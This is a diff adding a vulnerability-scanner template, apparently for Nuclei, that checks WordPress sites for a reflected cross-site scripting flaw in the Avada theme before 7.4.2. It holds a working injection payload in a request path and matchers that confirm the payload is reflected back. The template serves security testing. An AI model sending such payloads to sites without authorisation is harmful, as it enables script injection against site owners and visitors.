@@ -1,0 +1,35 @@
+id: avada-xss
+info:
+  name: WordPress Avada Website Builder <7.4.2 - Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - wp
+  - wordpress
+  - wp-theme
+  - avada
+  - wpscan
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/forums/search/z-->%22%3e%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E/'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"></script><script>alert(document.domain)</script>'
+    - avada-footer-scripts
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
